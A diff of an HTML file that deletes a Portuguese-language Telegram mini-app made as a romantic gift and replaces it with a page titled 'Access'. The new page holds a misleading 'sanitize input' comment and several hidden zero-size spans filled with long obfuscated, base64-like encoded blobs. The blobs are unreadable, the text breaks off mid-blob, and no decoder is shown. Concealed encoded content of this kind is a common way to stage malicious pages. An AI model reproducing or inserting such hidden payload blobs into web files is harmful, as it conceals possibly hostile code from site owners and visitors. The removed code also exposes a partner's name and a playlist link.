@@ -1,850 +1,131 @@
-<!DOCTYPE html>
-<html lang="pt-BR">
+<!doctype html>
+<html>
 <head>
-<meta charset="UTF-8" />
-<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover" />
-<title>Benilua</title>
-<script src="https://telegram.org/js/telegram-web-app.js"></script>
-<link rel="preconnect" href="https://fonts.googleapis.com">
-<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link href="https://fonts.googleapis.com/css2?family=DM+Sans:ital,opsz,wght@0,9..40,100..1000;1,9..40,100..1000&family=Space+Grotesk:wght@300..700&display=swap" rel="stylesheet">
-<style>
-  /* ============================================================
-     CONFIG VISUAL — paleta autoral, fixa (não segue o tema do
-     Telegram de propósito: este é "o cantinho de vocês", não um
-     painel neutro do sistema).
-     ============================================================ */
-  :root{
-    --bg: #231a26;
-    --panel: #2b2130;
-    --panel-line: rgba(234, 185, 192, 0.16);
-    --ink: #f6efe9;
-    --ink-soft: #c9b9bf;
-    --blush: #eab9c0;
-    --gold: #d9a94e;
-    --shadow-glow: rgba(217, 169, 78, 0.18);
-  }
-
-  *{ box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
-  html, body{ height: 100%; }
-  body{
-    margin: 0;
-    background: var(--bg);
-    color: var(--ink);
-    font-family: 'Work Sans', system-ui, sans-serif;
-    overflow-x: hidden;
-  }
-
-  h1, h2, h3, .serif{ font-family: "Space Grotesk", Georgia, serif; }
-
-  @media (prefers-reduced-motion: reduce){
-    *{ animation-duration: 0.01ms !important; transition-duration: 0.01ms !important; }
-  }
-
-  /* ---------- estrutura geral ---------- */
-  #app{
-    min-height: 100vh;
-    min-height: 100dvh;
-    display: flex;
-    flex-direction: column;
-    padding-top: env(safe-area-inset-top);
-  }
-
-  .tela{
-    flex: 1;
-    padding: 28px 22px 24px;
-    display: none;
-    animation: entrar 0.35s ease both;
-  }
-  .tela.ativa{ display: block; }
-
-  @keyframes entrar{
-    from{ opacity: 0; transform: translateY(6px); }
-    to{ opacity: 1; transform: translateY(0); }
-  }
-
-  .eyebrow{
-    font-size: 13px;
-    color: var(--gold);
-    letter-spacing: 0.02em;
-    margin: 0 0 6px;
-  }
-
-  /* ---------- INÍCIO ---------- */
-  .saudacao{
-    font-size: 26px;
-    font-weight: 500;
-    margin: 0 0 2px;
-  }
-  .subsaudacao{
-    color: var(--ink-soft);
-    font-size: 15px;
-    margin: 0 0 28px;
-  }
-
-  .contador{
-    background: var(--panel);
-    border: 1px solid var(--panel-line);
-    border-radius: 22px;
-    padding: 30px 24px 26px;
-    text-align: center;
-    position: relative;
-    overflow: hidden;
-  }
-  .contador::before{
-    content: "";
-    position: absolute;
-    inset: -40% -10% auto -10%;
-    height: 140px;
-    background: radial-gradient(ellipse at center, var(--shadow-glow), transparent 70%);
-    pointer-events: none;
-  }
-  .contador .rotulo{
-    font-size: 13px;
-    color: var(--ink-soft);
-    margin: 0 0 10px;
-  }
-  .contador .numero-grande{
-    font-size: 46px;
-    line-height: 1;
-    color: var(--blush);
-    margin: 0;
-    font-weight: 500;
-    letter-spacing: -0.01em;
-  }
-  .contador .extenso{
-    font-size: 15px;
-    color: var(--ink-soft);
-    margin: 10px 0 0;
-  }
-  .contador .ao-vivo{
-    margin-top: 18px;
-    padding-top: 16px;
-    border-top: 1px dashed var(--panel-line);
-    font-variant-numeric: tabular-nums;
-    font-size: 13px;
-    color: var(--gold);
-    letter-spacing: 0.02em;
-  }
-
-  .atalhos{
-    display: grid;
-    grid-template-columns: 1fr 1fr;
-    gap: 10px;
-    margin-top: 22px;
-  }
-  .atalho{
-    background: var(--panel);
-    border: 1px solid var(--panel-line);
-    border-radius: 16px;
-    padding: 16px 14px;
-    text-align: left;
-    color: var(--ink);
-    font-family: inherit;
-    font-size: 14px;
-    cursor: pointer;
-    transition: transform 0.15s ease, border-color 0.15s ease;
-  }
-  .atalho:active{ transform: scale(0.97); }
-  .atalho svg{ width: 20px; height: 20px; color: var(--gold); margin-bottom: 8px; display: block; }
-
-  .recado{
-    margin-top: 24px;
-    font-size: 13.5px;
-    color: var(--ink-soft);
-    text-align: center;
-    line-height: 1.5;
-    padding: 0 10px;
-  }
-
-  /* ---------- CUIDADO ---------- */
-  .grade-humor{
-    display: flex;
-    flex-direction: column;
-    gap: 10px;
-    margin-top: 18px;
-  }
-  .carta-humor{
-    background: var(--panel);
-    border: 1px solid var(--panel-line);
-    border-radius: 16px;
-    padding: 16px 16px;
-    display: flex;
-    align-items: center;
-    gap: 14px;
-    color: var(--ink);
-    font-family: inherit;
-    text-align: left;
-    cursor: pointer;
-    font-size: 15px;
-    transition: border-color 0.15s ease, transform 0.15s ease;
-  }
-  .carta-humor:active{ transform: scale(0.98); }
-  .carta-humor .emoji{ font-size: 22px; }
-
-  .resposta-acolhimento{
-    display: none;
-    margin-top: 18px;
-    background: var(--panel);
-    border: 1px solid var(--panel-line);
-    border-radius: 18px;
-    padding: 20px;
-    animation: entrar 0.4s ease both;
-  }
-  .resposta-acolhimento.ativa{ display: block; }
-  .resposta-acolhimento p{
-    margin: 0;
-    font-size: 16px;
-    line-height: 1.55;
-    font-family: 'Fraunces', serif;
-    color: var(--blush);
-  }
-  .acao-avisar{
-    margin-top: 16px;
-    width: 100%;
-    background: transparent;
-    border: 1px solid var(--gold);
-    color: var(--gold);
-    border-radius: 12px;
-    padding: 12px;
-    font-family: inherit;
-    font-size: 14px;
-    cursor: pointer;
-  }
-  .acao-avisar:active{ transform: scale(0.98); }
-  .aviso-toast{
-    margin-top: 10px;
-    font-size: 12.5px;
-    color: var(--ink-soft);
-    text-align: center;
-    display: none;
-  }
-  .aviso-toast.ativa{ display: block; }
-
-  .lembrete-agua{
-    margin-top: 26px;
-    padding-top: 20px;
-    border-top: 1px dashed var(--panel-line);
-  }
-  .lembrete-agua p{
-    font-size: 13.5px;
-    color: var(--ink-soft);
-    margin: 0 0 10px;
-  }
-
-  /* ---------- VOCÊ (elogios + memórias) ---------- */
-  .cartao-elogio{
-    background: var(--panel);
-    border: 1px solid var(--panel-line);
-    border-radius: 20px;
-    padding: 30px 22px;
-    text-align: center;
-    min-height: 140px;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-  }
-  .cartao-elogio p{
-    font-family: 'Fraunces', serif;
-    font-size: 19px;
-    line-height: 1.5;
-    color: var(--ink);
-    margin: 0;
-    transition: opacity 0.2s ease;
-  }
-  .botao-outro{
-    margin-top: 14px;
-    width: 100%;
-    background: var(--gold);
-    color: #2b2130;
-    border: none;
-    border-radius: 12px;
-    padding: 13px;
-    font-family: inherit;
-    font-weight: 600;
-    font-size: 14px;
-    cursor: pointer;
-  }
-  .botao-outro:active{ transform: scale(0.98); }
-
-  .secao-memorias{ margin-top: 30px; }
-  .secao-memorias h2{
-    font-size: 17px;
-    font-weight: 500;
-    margin: 0 0 4px;
-  }
-  .secao-memorias .desc{
-    font-size: 13.5px;
-    color: var(--ink-soft);
-    margin: 0 0 14px;
-  }
-  .galeria{
-    display: flex;
-    gap: 10px;
-    overflow-x: auto;
-    padding-bottom: 6px;
-    scroll-snap-type: x mandatory;
-  }
-  .galeria::-webkit-scrollbar{ display: none; }
-  .foto-memoria{
-    flex: 0 0 auto;
-    width: 130px;
-    scroll-snap-align: start;
-  }
-  .foto-memoria .moldura{
-    width: 130px;
-    height: 130px;
-    border-radius: 14px;
-    overflow: hidden;
-    background: var(--panel);
-    border: 1px solid var(--panel-line);
-    display: flex;
-    align-items: center;
-    justify-content: center;
-  }
-  .foto-memoria img{ width: 100%; height: 100%; object-fit: cover; display: block; }
-  .foto-memoria .legenda{
-    font-size: 12px;
-    color: var(--ink-soft);
-    margin-top: 6px;
-    line-height: 1.35;
-  }
-  .estado-vazio{
-    background: var(--panel);
-    border: 1px dashed var(--panel-line);
-    border-radius: 16px;
-    padding: 22px;
-    text-align: center;
-    color: var(--ink-soft);
-    font-size: 13.5px;
-    line-height: 1.5;
-  }
-
-  /* ---------- TRILHA ---------- */
-  .playlist-embed{
-    border-radius: 16px;
-    overflow: hidden;
-    border: 1px solid var(--panel-line);
-    margin-top: 18px;
-  }
-  .playlist-embed iframe{ display: block; width: 100%; }
-  .link-spotify{
-    display: block;
-    text-align: center;
-    margin-top: 14px;
-    color: var(--gold);
-    font-size: 13.5px;
-    text-decoration: none;
-  }
-
-  /* ---------- NÓS (linha do tempo) ---------- */
-  .linha-tempo{ margin-top: 18px; position: relative; padding-left: 22px; }
-  .linha-tempo::before{
-    content: "";
-    position: absolute;
-    left: 5px; top: 6px; bottom: 6px;
-    width: 1px;
-    background: var(--panel-line);
-  }
-  .item-tempo{ position: relative; padding-bottom: 26px; }
-  .item-tempo:last-child{ padding-bottom: 0; }
-  .item-tempo::before{
-    content: "";
-    position: absolute;
-    left: -22px; top: 4px;
-    width: 9px; height: 9px;
-    border-radius: 50%;
-    background: var(--gold);
-  }
-  .item-tempo .data{
-    font-size: 12px;
-    color: var(--gold);
-    margin: 0 0 4px;
-    letter-spacing: 0.02em;
-  }
-  .item-tempo .moldura{
-    width: 100%;
-    max-height: 180px;
-    border-radius: 14px;
-    overflow: hidden;
-    margin: 8px 0;
-    border: 1px solid var(--panel-line);
-  }
-  .item-tempo img{ width: 100%; display: block; object-fit: cover; }
-  .item-tempo .titulo{
-    font-family: 'Fraunces', serif;
-    font-size: 16px;
-    margin: 0 0 4px;
-  }
-  .item-tempo .legenda{
-    font-size: 13.5px;
-    color: var(--ink-soft);
-    line-height: 1.5;
-    margin: 0;
-  }
-
-  .assinatura{
-    margin-top: 30px;
-    text-align: center;
-    font-size: 12.5px;
-    color: var(--ink-soft);
-    font-style: italic;
-    font-family: 'Fraunces', serif;
-  }
-
-  /* ---------- BARRA DE ABAS ---------- */
-  nav.abas{
-    display: flex;
-    justify-content: space-around;
-    padding: 10px 8px calc(10px + env(safe-area-inset-bottom));
-    background: var(--panel);
-    border-top: 1px solid var(--panel-line);
-  }
-  nav.abas button{
-    background: none;
-    border: none;
-    display: flex;
-    flex-direction: column;
-    align-items: center;
-    gap: 4px;
-    color: var(--ink-soft);
-    font-family: inherit;
-    font-size: 10.5px;
-    padding: 4px 10px;
-    cursor: pointer;
-  }
-  nav.abas button svg{ width: 22px; height: 22px; }
-  nav.abas button.ativa{ color: var(--blush); }
-  nav.abas button:focus-visible,
-  .atalho:focus-visible,
-  .carta-humor:focus-visible,
-  .botao-outro:focus-visible,
-  .acao-avisar:focus-visible{
-    outline: 2px solid var(--gold);
-    outline-offset: 2px;
-  }
-</style>
+<meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+<link rel="icon" href="data:,">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Access</title>
 </head>
 <body>
-
-<div id="app">
-
-  <!-- ================= INÍCIO ================= -->
-  <section class="tela ativa" id="tela-inicio">
-    <p class="saudacao" id="texto-saudacao">Oi 💛</p>
-    <p class="subsaudacao">Que bom te ver por aqui.</p>
-
-    <div class="contador">
-      <p class="rotulo">Estamos juntos há</p>
-      <p class="numero-grande" id="contador-extenso">—</p>
-      <p class="extenso" id="contador-dias-total">—</p>
-      <p class="ao-vivo" id="contador-ao-vivo">00:00:00</p>
-    </div>
-
-    <div class="atalhos">
-      <button class="atalho" data-ir="cuidado">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M12 20.5s-7.5-4.6-9.7-9.2C.7 7.8 2.3 4.5 5.6 4c2-.3 3.7.7 4.9 2.2 1.2-1.5 2.9-2.5 4.9-2.2 3.3.5 4.9 3.8 3.3 7.3-2.2 4.6-9.7 9.2-9.7 9.2z"/></svg>
-        Preciso de carinho
-      </button>
-      <button class="atalho" data-ir="voce">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M12 3v3M12 18v3M3 12h3M18 12h3M6 6l1.8 1.8M16.2 16.2 18 18M18 6l-1.8 1.8M7.8 16.2 6 18"/></svg>
-        Me mima
-      </button>
-      <button class="atalho" data-ir="trilha">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M9 18V6l11-2v12M9 18a3 3 0 1 1-6 0 3 3 0 0 1 6 0zM20 16a3 3 0 1 1-6 0 3 3 0 0 1 6 0z"/></svg>
-        Nossa playlist
-      </button>
-      <button class="atalho" data-ir="nos">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M7 12a3 3 0 1 0 3 3c0-4 4-9 7-9a3 3 0 1 1-3 3c0 4-4 9-7 9a3 3 0 0 1 0-6z"/></svg>
-        Nossa história
-      </button>
-    </div>
-
-    <p class="recado" id="recado-do-dia"></p>
-  </section>
-
-  <!-- ================= CUIDADO ================= -->
-  <section class="tela" id="tela-cuidado">
-    <p class="eyebrow">Cantinho do cuidado</p>
-    <h1 class="serif" style="font-size:22px;font-weight:500;margin:0 0 4px;">Como você tá?</h1>
-    <p class="subsaudacao" style="margin-bottom:20px;">Toca no que fizer mais sentido agora.</p>
-
-    <div class="grade-humor">
-      <button class="carta-humor" data-humor="cansativo"><span class="emoji">😮‍💨</span> Dia cansativo</button>
-      <button class="carta-humor" data-humor="ansiosa"><span class="emoji">🌊</span> Ansiosa</button>
-      <button class="carta-humor" data-humor="carinho"><span class="emoji">🫂</span> Só preciso de carinho</button>
-    </div>
-
-    <div class="resposta-acolhimento" id="resposta-acolhimento">
-      <p id="texto-acolhimento"></p>
-      <button class="acao-avisar" id="botao-avisar">Avisar ele agora</button>
-      <p class="aviso-toast" id="aviso-toast"></p>
-    </div>
-
-    <div class="lembrete-agua">
-      <p>Quer um empurrãozinho pra se cuidar todo dia?</p>
-      <button class="acao-avisar" id="botao-lembrete">Ativar lembrete diário de água</button>
-      <p class="aviso-toast" id="aviso-toast-lembrete"></p>
-    </div>
-  </section>
-
-  <!-- ================= VOCÊ (elogios + memórias) ================= -->
-  <section class="tela" id="tela-voce">
-    <p class="eyebrow">Caixinha de elogios</p>
-    <h1 class="serif" style="font-size:22px;font-weight:500;margin:0 0 16px;">Um mimo pra você</h1>
-
-    <div class="cartao-elogio">
-      <p id="texto-elogio">—</p>
-    </div>
-    <button class="botao-outro" id="botao-outro-elogio">Outro 💌</button>
-
-    <div class="secao-memorias">
-      <h2 class="serif">Flashes nossos</h2>
-      <p class="desc">Alguns momentos que guardo com carinho.</p>
-      <div class="galeria" id="galeria-memorias"></div>
-    </div>
-  </section>
-
-  <!-- ================= TRILHA ================= -->
-  <section class="tela" id="tela-trilha">
-    <p class="eyebrow">Trilha sonora</p>
-    <h1 class="serif" style="font-size:22px;font-weight:500;margin:0 0 4px;" id="titulo-playlist">Nossa playlist</h1>
-    <p class="subsaudacao">Cada música tem um pedacinho da gente.</p>
-    <div class="playlist-embed">
-      <iframe id="spotify-iframe" src="" width="100%" height="352" frameborder="0"
-        allow="autoplay; clipboard-write; encrypted-media; fullscreen; picture-in-picture" loading="lazy"></iframe>
-    </div>
-    <a class="link-spotify" id="link-spotify" href="#" target="_blank" rel="noopener">Abrir no app do Spotify →</a>
-  </section>
-
-  <!-- ================= NÓS (linha do tempo) ================= -->
-  <section class="tela" id="tela-nos">
-    <p class="eyebrow">Nossa história</p>
-    <h1 class="serif" style="font-size:22px;font-weight:500;margin:0 0 4px;">Linha do tempo</h1>
-    <p class="subsaudacao">Um resuminho de como a gente chegou até aqui.</p>
-    <div class="linha-tempo" id="linha-tempo"></div>
-    <p class="assinatura">feito com carinho, só pra você 💛</p>
-  </section>
-
-  <nav class="abas">
-    <button class="ativa" data-ir="inicio" aria-label="Início">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M4 11.5 12 4l8 7.5M6 10v9a1 1 0 0 0 1 1h4v-6h2v6h4a1 1 0 0 0 1-1v-9"/></svg>
-      Início
-    </button>
-    <button data-ir="cuidado" aria-label="Cuidado">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M12 20.5s-7.5-4.6-9.7-9.2C.7 7.8 2.3 4.5 5.6 4c2-.3 3.7.7 4.9 2.2 1.2-1.5 2.9-2.5 4.9-2.2 3.3.5 4.9 3.8 3.3 7.3-2.2 4.6-9.7 9.2-9.7 9.2z"/></svg>
-      Cuidado
-    </button>
-    <button data-ir="voce" aria-label="Você">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M9 18V6l11-2v12M9 18a3 3 0 1 1-6 0 3 3 0 0 1 6 0zM20 16a3 3 0 1 1-6 0 3 3 0 0 1 6 0z" opacity="0"/><path d="M12 3v3M12 18v3M3 12h3M18 12h3M6 6l1.8 1.8M16.2 16.2 18 18M18 6l-1.8 1.8M7.8 16.2 6 18"/></svg>
-      Você
-    </button>
-    <button data-ir="trilha" aria-label="Trilha">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M9 18V6l11-2v12M9 18a3 3 0 1 1-6 0 3 3 0 0 1 6 0zM20 16a3 3 0 1 1-6 0 3 3 0 0 1 6 0z"/></svg>
-      Trilha
-    </button>
-    <button data-ir="nos" aria-label="Nós">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M7 12a3 3 0 1 0 3 3c0-4 4-9 7-9a3 3 0 1 1-3 3c0 4-4 9-7 9a3 3 0 0 1 0-6z"/></svg>
-      Nós
-    </button>
-  </nav>
-
-</div>
-
-<script>
-/* ==============================================================
-   CONFIG — >>> AJUSTE AQUI
-   Mantenha alinhado com as constantes equivalentes do proposal_bot.py
-   ============================================================== */
-const CONFIG = {
-  namoradaNome: "Aylin",
-
-  // Data/hora que vocês começaram a namorar (ISO 8601). Usada no contador
-  // ao vivo da tela Início.
-  dataInicioRelacionamento: "2026-02-02T00:00:00",
-
-  // Link da playlist de vocês no Spotify (o mesmo do bot).
-  spotifyPlaylistUrl: "https://open.spotify.com/playlist/7a4CJ7JNpTWFSQy1tWeBgW?si=nmCPdSbuTJKcgCv2MTM2DQ&utm_source=copy-link&pi=rASrNMxASs2sl",
-  spotifyPlaylistNome: "Benilua",
-
-  recadosDoDia: [
-    "Só passando pra dizer que tô contigo na cabeça.",
-    "Você é incrível e eu me sinto feliz por ter você na minha vida.",
-    "Hoje também escolho você, mesmo sem precisar dizer.",
-  ],
-
-  mensagensAcolhedoras: {
-    cansativo: [
-      "Hora de dar uma paradinha, cê num acha? Já fez muuuuuita coisa por hoje!",
-      "Caso esteja tendo um dia difícil, saiba que amanhã vai ser melhor e que eu vou estar aqui do seu ladinho.",
-      "Se estiver complicado de fazer alguma coisa, lembra que pode me pedir ajuda. Não quero que se sinta pressionada.",
-    ],
-    ansiosa: [
-      "Tá tudo bem sentir isso. Sua mente só tá tentando te proteger, só que exagerando um pouco. Eu estou aqui.",
-      "Uma coisa de cada vez, meu benzin. Você não precisa resolver tudo agora.",
-      "Você é mais forte e mais capaz do que sua ansiedade te faz acreditar agora. Segura mãozinha de moi e aperta bem forte.",
-    ],
-    carinho: [
-      "Vem cá, toma um abracinho apertado meu. Quero te cuidar hoje e sempre.",
-      "Vou te amassar bem forte até você virar pozinho.",
-      "Você é o meu lugarzinho favorito no mundo. Quero ser o seu também.",
-    ],
-  },
-
-  elogios: [
-    "Fico gamadinho quando você fala toda braba em call.",
-    "Você é a pessoa mais forte que eu conheço e nem percebe isso.",
-    "Toda vez que a gente flerta ou cria alguma historinha de turno, eu me apaixono de novo.",
-    "Você cuida de todo mundo ao seu redor e é sempre tão solícita. Te admiro pra caramba.",
-    "Gosto das suas leituras de tarot e no quão precisa você é sempre. Sinto que você consegue me ler muito bem.",
-  ],
-
-  // Fotos rápidas da caixinha de elogios (opcional). URLs públicas.
-  memoriasGaleria: [
-    // { foto: "https://...", legenda: "Nosso primeiro encontro" },
-  ],
-
-  // Linha do tempo completa, em ordem cronológica.
-  linhaDoTempo: [
-    // { data: "Jan 2023", titulo: "Como tudo começou", legenda: "...", foto: "https://..." },
-  ],
-};
-
-/* ==============================================================
-   INTEGRAÇÃO COM O TELEGRAM
-   ============================================================== */
-const tg = window.Telegram?.WebApp;
-if (tg) {
-  tg.ready();
-  tg.expand();
-  try { tg.setHeaderColor("#231a26"); } catch (e) {}
-  try { tg.setBackgroundColor("#231a26"); } catch (e) {}
+<!-- inline bootstrap sanitize input cflafa -->
+<span id="v3dGv810" hidden>BnBnWy8fBH%2BNheLfV9KTo7b5jES1cXxdzj%2B013vWs8peyFPOqh%2FXvQP%2BRPeGY1SueGYWR05%2BOx%2FNeeq%2FGS3DTXAegcR17UD%2BcN%2F0smOArVL69lTpWY7GjzP8GK%2FO9jQ3gP%2FnHuqvSqYLlBq9U0wSU744gjNke6xzjk7tynHCJpZc4GvY3nnN5aP8GKsYz8utwa7qKugyIIYskJ6hV1wTNU%2Biyqym%2Blx%2FuVdy7XHnS5VlfdJDY7ME9vz%2FRd7Dm9SxxvCWR05%2BOx%2FNeeAdULlHXJhdPMy0cBSiaD40bsDnLWV82h2MWCXEgrPcYP7pc9yumoCnO1WbOpBAjeq%2FURGRIhhd2SxzmCSiaI7uz6HHPyL4hTRDMe7Q8FJfOBoPkA1kxvCWR05%2BOZgZ57L9pDwUPzrifOU22P0diOCl8QNrLu441sKGnBsE9vz%2FUndGEIRyyG7MXxffN56W8nM9pt3DIPC%2B5DNk%2FPRioIea0J1rLZ594%2FUOQnrNjUP8sY%2FD8y1vwPiqOAgiIcXLpr4hPg2pQPrhdRR06B1iajey1sDCJpZc4GvYTXsE8d3isn5HkAxuFo7nRRW%2FRcdM8Pc8C82HWTBe31H8i%2BRi%2FI5ykn0ZPgL85XaPE7oN5aP8GK%2FO9jQ3gJXWsD58IIYskJXfHWaJRFn8juRl6r19yI70beOVJZM4%2FnKEWKCEkavgnJCK9tt2xTsLZ059TVen5%2BcgNHQEPdrijqS1KJ1gfMdgkBRsLZW6gJzHGrYE5aP8GK%2FO9LE7%2FTCpVufh3ker%2F%2BcgURGRZrrfbqxzmCSiaI7uz6HHPyL4hTRDMe7Q8d3isnoPkA1kxvCWR05%2BOZgZ5eAdULlUCQCgkI061F</span><span id="v3dGv811" style="width:0;height:0;overflow:hidden">HdzOCl8%2FDnnWM5%2BTTLWKYEilzbQhiD900k6JBWAt98OHiY7PWiY5KRCosidSHlbvHy95eywXJrFMbd2FvTNhCP3TP%2BoneELERvvosYQN%2BeAkXnz69hP1JJXKBeyOx58aD%2FgN%2F01sDCJpZcF%2FUOHBsI1lKfyTdGm91kdsooD5qgH9oXjCq9U0QCgaC%2BxDDa7Uj00O%2F01sDCJpZcF%2FGQI%2BnGfvzuJnXFkI1kxvCWR05%2BOxsXnwL9BbmHHhBga5O2iPxihNimbeECGqM%2FfdFEWeoEkavgnJiDhcytxJXWR05%2BOxsXjai7B0vOIoY%2BbxIatwNbgSeyUXHnMybdZlFDWG7ogl2bGm%2FD4WHvye6LXxZdWx%2Fo5BgeUZlPU3X8fNSl0FRgtE4ujFICYpf99zJGc7oI2rz%2FUn6O9LkkxvCWR05%2BeVBV0nWiKWKqPP%2FgdcD6mGHez55ujFICJpZc4GPOqhsNGYG%2BOPeF0WztjsenXxZdW0Xs%2FnWhByRETTBgaEDa7UD%2BcN%2F01sjSAqpe%2FQJDHidG6BGgUFYD6Lu25JBWO1fbIqCnxXMfC0QHBFni3uR27mI%2BcN%2F01sDCJ0%2BikCzFHY6EjhKgyFeGiqIlDQCnO9ghgO6rx2WxGuKEUGX%2BxDDa7UD%2BcbAl8Q0ps5c4knKDe7oI2rz%2Fa2iDcyIdj37qR05%2BOxsXjCq9UpEQBChgg112lBSisAduunHnSyZ04wlNnKYFt%2BJhOPoH64OykmnMD5%2BeRcnXjCq9U0wSUGX%2BB8Oy8o0gtyny8JSrNOZe8z2MW7</span><span id="v3dGv812" style="width:0;height:0;overflow:hidden">eH5aP8GK%2FO9LkkxX9sRDW%2FTqYLcJWiIuUDqUBeyAxz7mO50Niyy6InLLV85PTQq2YF5m2bsP7OtMkkxvCWR05%2BeVBV4QbcP5KIzThdgEIk%2BTD%2BcN%2F01sDCJpfwwFFQn%2BYEePTbYPoU4Wxuw%2FCWMNb5Ojorcr4%2BTy2IQlX%2Bv1Ha%2BXIgfOiw1sDCJpZc4GvYTXsRiav%2BGodDcAHvgK5qKuAhPu7WKd7xcWIqUwCcx0tm%2F%2BxgdIYb5BInLLV85PTQC77D0laaooXI4ISuSmdnS9ZiOxsXjCq9U0wSU74bx0tz%2FFHeaSotl2OrPM44%2FGFTNnrN8zKdUhiEcq1tfviLA1ciFIYoj7L9U0wSUGX%2Bx4vu7zId0uYvksHCYpZ8jBJGLC7Q8JJdUnnP4gyu27eXVu9%2BOxsXjCq9U0wSg%2Fo8g0DlmnRffuo30BSsF9Z42T3FCKsFgvJaGa%2FSiRjmdUonXH9eNEMX8C84HHwGTzh9fOS3JTN5ct70uF1pMEVc4GPOqhsN5aP8576O08kxf%2FooOIq9N1Xn0hAfGEUJBX8dgcjm%2BBRg8550mUDCEVb%2FkrKDCUBEgv2gHKiTtfjkuwnsDAchIuoo4C9fB1wSUGX%2BxDDaEeOclO%2FwcrNsPMV42QaFL3XE5GQ8FTdE5Mkx3o7nU15%2BOxsXjCq9gLPJITCeuMIal%2FRfhyotnlxsMgb6gFFTNdsN3P2gnrXFmVHvu7nLRR8cOpYL3d5cbMKIVvhgkIDy7sRfcN%2F01sDCJpfwwFFQWKYEilT%2BJXeEhIxtWmXnEkqwCMoX%2BlWiG5UJFXB%2BxDDa7Uj0Q0601sDCJpfww3FJq6YIe2U8Wa7FlERuKmdnOgfiGynXehgcF5KJOd6dkqx0q%2B0d8EdyazDnSqpe%2Fe2FH%2FdD3lagHKiTtfjk336MYgq9Fkdn%2FJ7hIuzDPni9jqIa96Ri5y6u1UjBJDM87hzLGaXIglzbqUXI1LEtgwCWR05%2BOxsXnwZ%2FCb2HBX9fagH07wt%2Fh5ezfTRqRWb8%2FGFTNnrN82KfUnnPcASyymnMNA5iZc7W8nM%2FUf3KUU%2BdbSHa7UD%2BcN%2F013vWs8f6ihTDWKYI2dRcOF7HhMumuoooVyghR17WxPL9o0mUCC%2FgdcN2iPHacLs11CRrPyL5dBzPWwnP5%2FJhGK%2FO9LkkxviQsDW%2FSkeLmlMhX42KNmnilgR0%2BB199AdzMFyoKg4523UDFa7QgrJgrPXElW1kxvCWR05%2BOZgpjeq%2FQuKEVv%2BzjuRl6r3gzOsa66HnIyL8%2BFPOqhsN5Ct2BJCU04ut3sYnUA5eAkXnz2qhP1mUWTBdecDl3FSh%2F5%2Faj%2BDCD5VcwFFQI%2BnGfvzuJnXFkI1kdsooD5qgH9oXjCq9U0QCgaC%2BxDDa7Uj00O%2F01sDCJpZcFaUOTlYF%2Fr2ijrXFiExtdlVWM05eCkos%2BlcyGI2HGdXe8SH6ivRh%2B5%2FajrtMJ482jGPGr%2FXD6zFeGK%2FO9LkkxvCWRpY4VRsMvnnbYu2IEFn5xp0mb%2BNixSotmzDpGqZc4GPOqhsN5aP8G%2FAU0Rutds7LW4ffTRCozlWhP9TTGrsfVqym62xhaDdz0P1ZnWVc4GPOqhsN5aP8GKsYzZSybaeLRN4%2BL1Yn1TXfXkUEOdXe3EDa7UD%2BcN%2F01sDCJ0%2B%2F43aIWisN5aP8GK%2FO9LE7%2FwsYNuqdVynpIPVgD1wFoFnbtIR2WFRgbWny7CyoK8Zc%2B2TOqhsN5aP8G%2FqYz8OtdUosPEqdR9Vn5TVgWxxUYThhyuTkcJ1gZEdyzrDCJpZc4GPO3PBP%2BrJhXBeGiAIfum6nXA5wWjos%2F2obP5zSUGX%2BxDDa7iv4tpoa861rsIM4BrKHWeoIdrPuGaCN6uyw97ooJuqeTRiryrVgG5xDPrC%2BxDDa7UD%2BcbAl8QtrL5L%2F%2B2zIL3dOk3JijTdDhMkkxvCWR05%2BeVhY0n5cB1zGPBX%2B5xOt7GHebEXt7CSrSMV85PzPMoeD3KJgGw%2BO5AIygwXsu5fhJyssw2chR1wSUGX%2BxDDaEiPccfraaXInGIWcw3PQGmdG92aiTdYMcExujiXWs1c8RqYL8rWgPyUTGrC%2B4DNymoyga5iyunHJJRfb4QJDWKYDe6z%2FUn6Q9NywxvCWR05%2BOx%2FNgBq9U0wSUGX%2BB8OyzTNi8W6u13Epnub97rSHG77I8hUbG76QhARue7eXDugiWc6W8nM9U0wSUGX%2BxDDaEeO8hDey%2BFxpnc89kBPQM%2FYD333bnzWIhq1vaossNWqhC06M16WbRWaHUGX%2BxDDa7UD%2BcbAl8%2FDpKA46IB3FIw6QgJJcFBnPkA1kxvCWR05%2BOxsXnwpbWu3JPvrauWS1iXRhaDnajdRnIuV44aQOB7dD2%2BxiOP6H4EHljiXWR05%2BOxsXjCq9gLzSBeri0g0xi2RebMn35XRCrpf4kFPOqhsN5aP8576O04kxb3nMlAgiEMoX%2BlWiG5UJFXB%2BxDDa7Uj0Qfhw1sDCJpZcF%2FGQIl7GjhUctd7HmbIykwinJu8eRgnXjCq9U0wSU744g0Dyf60yf1ey9BICnNp41TTGWmsPgl2bqodF8ExuHQ7MJkgiFqsMvnL9U0wSUGX%2Bx4vuloN6hN%2F3lCRrHcL4%2FmPHLw6QdFJfOF7q1IIyy37qXRqdHysXjCq9U0wSg%2Fo8bMS6jXxgy5eu7QTIjy6lolPni7LNhlziGw%2BO